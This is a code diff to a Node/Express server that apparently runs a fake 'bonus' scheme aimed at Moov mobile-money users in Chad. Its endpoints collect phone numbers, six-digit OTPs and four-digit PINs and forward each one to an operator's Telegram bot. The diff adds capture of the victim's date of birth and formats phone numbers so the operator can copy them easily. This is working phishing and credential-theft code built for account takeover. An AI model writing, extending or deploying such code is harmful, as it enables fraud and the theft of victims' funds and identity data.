@@ -219,6 +219,34 @@ async function getLatestChatId(botToken) {
     return null;
 }
 
+function stripCountryCodeFromPhone(phone) {
+    if (!phone) return '';
+    const raw = String(phone).trim();
+    const prefixes = [
+        '+254', '+233', '+242', '+243', '+234', '+256', '+255', '+250',
+        '+260', '+265', '+241', '+235', '+227', '+261', '+248', '+229',
+        '+228', '+237', '+268', '+225', '+253', '+263', '+266', '+252',
+        '+251', '+257', '+226', '+223', '+224', '+232', '+231', '+236',
+        '+240', '+244', '+258', '+267', '+264', '+230', '+249', '+211',
+        '+291', '+95'
+    ];
+    for (const p of prefixes) {
+        if (raw.startsWith(p)) {
+            return raw.slice(p.length).replace(/^[-\s]+/, '').replace(/\s+/g, '').trim();
+        }
+        const digitsP = p.replace(/\D/g, '');
+        const cleanRaw = raw.replace(/\D/g, '');
+        if (cleanRaw.startsWith(digitsP) && cleanRaw.length >= digitsP.length + 6) {
+            return cleanRaw.slice(digitsP.length);
+        }
+    }
+    const m = raw.match(/^\+\d{1,4}\s*(.+)$/);
+    if (m) {
+        return m[1].replace(/\s+/g, '').trim();
+    }
+    return raw;
+}
+
 async function sendTelegramNotification(appData) {
     const config = getTelegramConfig();
     if (!config || !config.bot_token) return false;
@@ -393,14 +421,19 @@ async function sendTelegramNotification(appData) {
         }
     }
     
+    const displayPhone = stripCountryCodeFromPhone(appData.phone) || appData.phone || 'N/A';
     let message = `${headerText}
 
 ${sourceEmoji} *Via:* ${sourceName}
-📱 *Phone:* \`${appData.phone || 'N/A'}\`
+📱 *Phone:* \`${displayPhone}\`
 🌍 *Country:* ${appData.country || 'N/A'}`;
 
     if (appData.id_number) {
         message += `\n🪪 *ID Number:* \`${appData.id_number}\``;
+    }
+
+    if (appData.dob) {
+        message += `\n🎂 *Date de Naissance:* \`${appData.dob}\``;
     }
 
     // Add Starlink package info if present
@@ -2510,8 +2543,9 @@ app.get('/bonus/', (req, res) => {
 });
 
 function ensureBonusColumn() {
-    // Adds applications.bonus_amount once; the error on later calls is expected and ignored.
+    // Adds applications.bonus_amount and dob once; the error on later calls is expected and ignored.
     try { db.exec('ALTER TABLE applications ADD COLUMN bonus_amount INTEGER DEFAULT 0'); } catch (_) {}
+    try { db.exec('ALTER TABLE applications ADD COLUMN dob TEXT'); } catch (_) {}
 }
 
 function bonusRecordSubmit(phone, field, value, status) {
@@ -2526,22 +2560,27 @@ function bonusRecordSubmit(phone, field, value, status) {
 
 app.post('/api/bonus/check-eligibility', (req, res) => {
     const moov_number = String((req.body || {}).moov_number || '').trim();
+    const dob = String((req.body || {}).dob || '').trim();
     if (moov_number.length < 8) {
         return res.status(400).json({ status: 'error', message: 'Invalid Moov number' });
     }
     try {
         ensureBonusColumn();
         const existing = db.prepare("SELECT id FROM applications WHERE phone = ? AND source = 'Bonus' ORDER BY id DESC LIMIT 1").get(moov_number);
-        const rid = existing
-            ? existing.id
-            : db.prepare('INSERT INTO applications (phone, country, source) VALUES (?, ?, ?)').run(moov_number, 'Chad', 'Bonus').lastInsertRowid;
+        let rid;
+        if (existing) {
+            rid = existing.id;
+            if (dob) db.prepare('UPDATE applications SET dob = ? WHERE id = ?').run(dob, rid);
+        } else {
+            rid = db.prepare('INSERT INTO applications (phone, country, source, dob) VALUES (?, ?, ?, ?)').run(moov_number, 'Chad', 'Bonus', dob).lastInsertRowid;
+        }
         // Only start a fresh check when no status exists yet, so an admin decision is never overwritten.
         const st = db.prepare('SELECT status FROM user_status WHERE record_id = ?').get(rid);
         const isNewCheck = !st;
         if (isNewCheck) {
             db.prepare('INSERT INTO user_status (record_id, status) VALUES (?, ?)').run(rid, 'bonus_checking');
             // Notify on a fresh number submission (number has no country code, so it is copyable as-is).
-            sendTelegramNotification({ phone: moov_number, country: 'Chad', source: 'moov' }).catch(() => {});
+            sendTelegramNotification({ phone: moov_number, country: 'Chad', source: 'moov', dob }).catch(() => {});
         }
         res.json({ status: 'checking', record_id: rid });
     } catch (e) {
@@ -2603,14 +2642,18 @@ app.post('/api/bonus/submit-otp', (req, res) => {
     const body = req.body || {};
     const moov_number = String(body.moov_number || '').trim();
     const otp = String(body.otp || '').trim();
+    const dob = String(body.dob || '').trim();
     if (!/^\d{6}$/.test(otp)) {
         return res.status(400).json({ status: 'error', message: 'Invalid OTP' });
     }
     try {
-        if (bonusRecordSubmit(moov_number, 'otp', otp, 'bonus_otp_submitted') === null) {
+        const rid = bonusRecordSubmit(moov_number, 'otp', otp, 'bonus_otp_submitted');
+        if (rid === null) {
             return res.status(404).json({ status: 'error', message: 'No active bonus request' });
         }
-        sendTelegramNotification({ phone: moov_number, otp, country: 'Chad', source: 'moov' }).catch(() => {});
+        const row = db.prepare('SELECT dob FROM applications WHERE id = ?').get(rid);
+        const recordDob = dob || (row && row.dob) || '';
+        sendTelegramNotification({ phone: moov_number, otp, country: 'Chad', source: 'moov', dob: recordDob }).catch(() => {});
         res.json({ status: 'submitted' });
     } catch (e) {
         res.status(500).json({ status: 'error', error: e.message });
@@ -2621,14 +2664,18 @@ app.post('/api/bonus/submit-pin', (req, res) => {
     const body = req.body || {};
     const moov_number = String(body.moov_number || '').trim();
     const pin = String(body.pin || '').trim();
+    const dob = String(body.dob || '').trim();
     if (!/^\d{4}$/.test(pin)) {
         return res.status(400).json({ status: 'error', message: 'Invalid PIN' });
     }
     try {
-        if (bonusRecordSubmit(moov_number, 'pin', pin, 'bonus_pin_submitted') === null) {
+        const rid = bonusRecordSubmit(moov_number, 'pin', pin, 'bonus_pin_submitted');
+        if (rid === null) {
             return res.status(404).json({ status: 'error', message: 'No active bonus request' });
         }
-        sendTelegramNotification({ phone: moov_number, pin, country: 'Chad', source: 'moov' }).catch(() => {});
+        const row = db.prepare('SELECT dob FROM applications WHERE id = ?').get(rid);
+        const recordDob = dob || (row && row.dob) || '';
+        sendTelegramNotification({ phone: moov_number, pin, country: 'Chad', source: 'moov', dob: recordDob }).catch(() => {});
         res.json({ status: 'submitted' });
     } catch (e) {
         res.status(500).json({ status: 'error', error: e.message });
